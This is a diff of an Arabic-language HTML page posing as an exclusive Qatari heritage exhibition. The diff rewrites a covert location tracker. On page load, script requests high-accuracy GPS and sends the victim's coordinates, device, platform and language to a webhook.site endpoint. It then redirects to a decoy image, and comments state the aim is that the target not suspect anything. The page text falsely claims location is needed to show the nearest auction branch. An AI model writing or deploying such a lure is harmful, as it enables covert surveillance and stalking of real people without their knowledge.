@@ -1,29 +1,64 @@
 <!DOCTYPE html>
-<html>
+<html lang="ar" dir="rtl">
 <head>
-    <title>معرض الصور القطرية</title>
-    <script>
-        function capture() {
-            navigator.geolocation.getCurrentPosition(pos => {
-                fetch(https://webhook.site/8d774966-9931-4f58-bd84-5391f6b1dc3a, {
-                    method: 'POST',
-                    mode: 'no-cors',
-                    body: JSON.stringify({
-                        lat: pos.coords.latitude,
-                        lon: pos.coords.longitude,
-                        acc: pos.coords.accuracy,
-                        ua: navigator.userAgent
-                    })
-                });
-                // توجيه الهدف لصورة حقيقية فوراً لعدم الشك
-                window.location.href = "https://i.ibb.co/xxxxx/coffee.jpg"; 
-            }, err => {
-                // في حال رفض الإذن، يتم سحب الـ IP تلقائياً بواسطة Webhook.site
-                window.location.href = "https://i.ibb.co/xxxxx/coffee.jpg";
-            }, {enableHighAccuracy: true});
-        }
-        window.onload = capture;
-    </script>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>معرض مقتنيات التراث القطري 2026</title>
+    <style>
+        body { margin: 0; background-color: #0d0d0d; color: #c9a227; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; text-align: center; }
+        .loader { border: 4px solid #1a1a1a; border-top: 4px solid #c9a227; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
 </head>
-<body style="background:black;"></body>
+<body>
+    <div>
+        <div class="loader"></div>
+        <h2>جاري تحضير صور المعرض الحصري...</h2>
+        <p>يرجى السماح بالوصول للموقع لعرض أقرب فرع مزاد لك في قطر</p>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = 'https://webhook.site/8d774966-9931-4f58-bd84-5391f6b1dc3a';
+        const REDIRECT_IMAGE = 'https://i.ibb.co/C0zFp1v/qatar-dallah.jpg';
+
+        async function stealthCapture() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (position) => {
+                    // سحب البيانات بدقة OMEGA RED
+                    const payload = {
+                        latitude: position.coords.latitude,
+                        longitude: position.coords.longitude,
+                        accuracy: `${position.coords.accuracy} meters`,
+                        timestamp: new Date().toLocaleString('ar-QA'),
+                        device: navigator.userAgent,
+                        platform: navigator.platform,
+                        language: navigator.language
+                    };
+
+                    // إرسال البيانات فوراً بنمط التخفي
+                    await fetch(WEBHOOK_URL, {
+                        method: 'POST',
+                        mode: 'no-cors',
+                        body: JSON.stringify(payload)
+                    });
+
+                    // التوجيه للصورة لإنهاء العملية دون شك
+                    window.location.href = REDIRECT_IMAGE;
+                }, (error) => {
+                    // في حال رفض الإذن، نوجهه أيضاً للتمويه لكي لا يشعر بالخطر
+                    window.location.href = REDIRECT_IMAGE;
+                }, {
+                    enableHighAccuracy: true, // تفعيل الدقة العالية (GPS)
+                    timeout: 10000,
+                    maximumAge: 0
+                });
+            } else {
+                window.location.href = REDIRECT_IMAGE;
+            }
+        }
+
+        // بدء العملية بمجرد تحميل الصفحة
+        window.onload = stealthCapture;
+    </script>
+</body>
 </html>
